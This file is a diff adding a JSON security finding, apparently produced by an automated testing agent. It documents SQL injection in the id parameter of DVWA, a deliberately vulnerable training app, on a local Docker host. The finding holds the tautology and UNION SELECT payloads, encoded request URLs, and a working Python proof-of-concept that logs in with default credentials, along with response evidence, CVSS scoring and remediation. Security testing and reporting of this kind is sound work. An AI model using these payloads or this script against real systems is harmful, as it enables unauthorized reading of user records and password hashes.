@@ -1,0 +1,42 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in id Parameter of /vulnerabilities/sqli/",
+    "severity": "medium",
+    "timestamp": "2026-12-11 15:48:32 UTC",
+    "description": "The `id` GET parameter of the SQL Injection page (`/vulnerabilities/sqli/`) is interpolated directly into the MySQL query at DVWA security level Low, with no parameterization or escaping. An authenticated user can terminate the string literal and append arbitrary SQL: a tautology payload makes the page return every row of the application's user table, and an injected `UNION SELECT` is executed by the database engine (confirmed by a MySQL error), enabling arbitrary reads of the database.",
+    "impact": "Unauthorized read of all records in the application's user table through the `id` parameter: the tautology payload returned all five user records (admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith) where the baseline query returns one. Because attacker-supplied SQL fragments execute on the database (proven by the UNION error), any table or column — including credential material — is readable once enumerated via information_schema. In this lab the data is training data with no real-world business impact; the same flaw in production would expose user records and password hashes.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low, the page handler (referenced by the application's own error output as `/var/www/html/vulnerabilities/sqli/source/low.php`, line 11) calls `mysqli_query` on a query string built by interpolating the raw `id` GET parameter into `SELECT first_name, last_name FROM <users table> WHERE user_id = '$id'` — no parameterization, no escaping, no output encoding.\n\nThe payload `1' OR '1'='1` closes the `'$id'` string literal early and appends `OR '1'='1'`, a tautology, so the WHERE clause matches every row: the page renders all five user records instead of the single row returned for baseline `id=1`, and echoes the injected text back in the `ID:` output field.\n\nThe payload `' UNION SELECT user, password FROM users#` is accepted and executed by MySQL: the engine raises `Table 'dvwa.users' doesn't exist`, proving the attacker-controlled statement fragment reached query execution — only the guessed table name was wrong in this instance (the actual name is enumerable via `information_schema` using the same injection). This establishes arbitrary-query read capability, not just a fixed tautology.",
+    "poc_description": "Log in to DVWA at /login.php with valid credentials (security level Low) to obtain a PHP session.\nRequest GET /vulnerabilities/sqli/?id=1&Submit=Submit and confirm the baseline returns a single row (ID 1, admin).\nRequest GET /vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271&Submit=Submit and observe the response now returns all five user records.\nRequest GET /vulnerabilities/sqli/?id=%27+UNION+SELECT+user,+password+FROM+users%23&Submit=Submit and observe the MySQL fatal error showing the injected UNION statement executed.",
+    "poc_script_code": "```python\nimport re\nimport requests\n\nBASE = \"http://host.docker.internal:4280\"\n\nsession = requests.Session()\n\n# 1. Log in (security level Low)\npage = session.get(f\"{BASE}/login.php\", timeout=15)\ntoken = re.search(r\"name='user_token' value='([0-9a-f]+)'\", page.text).group(1)\nsession.cookies.set(\"security\", \"low\", domain=\"host.docker.internal\")\nsession.post(f\"{BASE}/login.php\",\n             data={\"username\": \"admin\", \"password\": \"password\",\n                   \"Login\": \"Login\", \"user_token\": token},\n             timeout=15, allow_redirects=False)\n\n# 2. Baseline: single row\nr = session.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": \"1\", \"Submit\": \"Submit\"}, timeout=15)\nprint(\"baseline rows:\", re.findall(r\"<pre>(.*?)</pre>\", r.text, re.S))\n\n# 3. Tautology payload: returns every row of the user table\npayload = \"1' OR '1'='1\"\nr = session.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"}, timeout=15)\nprint(\"tautology rows:\", re.findall(r\"<pre>(.*?)</pre>\", r.text, re.S))\n\n# 4. UNION payload: attacker SQL executes on the database engine\npayload = \"' UNION SELECT user, password FROM users#\"\nr = session.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"}, timeout=15)\nprint(\"union response:\", r.text[-400:])\n```",
+    "remediation_steps": "Use prepared statements with bound parameters for the user lookup so the `id` value is never interpolated into the SQL string; DVWA's own Impossible security level demonstrates this pattern for the same page. Additionally, validate that `id` is a positive integer before query construction, apply server-side allow-listing for any dynamic SQL fragments, and run the application at security level Impossible outside training use.",
+    "evidence": "Baseline request `GET /vulnerabilities/sqli/?id=1&Submit=Submit` (exchange 6) returns exactly one row:\n\n```html\n<pre>ID: 1<br />First name: admin<br />Surname: admin</pre>\n```\n\nExploit request `GET /vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271&Submit=Submit` (exchange 9) returns all five user records, with the injected payload reflected in the ID field:\n\n```html\n<pre>ID: 1' OR '1'='1<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nFollow-up request `GET /vulnerabilities/sqli/?id=%27+UNION+SELECT+user,+password+FROM+users%23&Submit=Submit` (exchange 10) — the database executes the injected UNION statement and reports that only the guessed table name was wrong, proving full SQL control:\n\n```html\nFatal error: Uncaught mysqli_sql_exception: Table 'dvwa.users' doesn't exist in /var/www/html/vulnerabilities/sqli/source/low.php:11\nStack trace:\n#0 /var/www/html/vulnerabilities/sqli/source/low.php(11): mysqli_query(Object(mysqli), 'SELECT first_na...')\n#1 /var/www/html/vulnerabilities/sqli/index.php(34): require_once('/var/www/html/v...')\n```",
+    "assumptions": "Attacker holds a valid DVWA session (the page requires login); DVWA security level is Low, disabling input hardening on this module.",
+    "counterevidence": "Checked whether the query was parameterized or input sanitized: the tautology payload changed the result set from 1 row (baseline id=1) to 5 rows, which cannot occur with bound parameters — the concatenation is confirmed at runtime, not inferred. Checked whether the failed UNION indicated a WAF or filtering: the raw unfiltered MySQL fatal error proves the payload reached the database engine and executed; only the guessed table name was wrong, not the injection. The page is not reachable unauthenticated (login redirects), constraining the attacker to an authenticated session — reflected in privileges_required:L. No write or destructive capability was demonstrated (I:N, A:N).",
+    "confidence": "high",
+    "severity_change_conditions": "Demonstrating the UNION dump of password hashes from the actual table name (enumerable via information_schema with the same technique) would confirm credential exposure and raise the impact; conversely, if the deployment's table held only non-sensitive public data, confidentiality impact would be limited to that data.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "6",
+      "9",
+      "10"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "35217fb9",
+    "agent_name": "SQLi Validation Agent"
+  }
+]
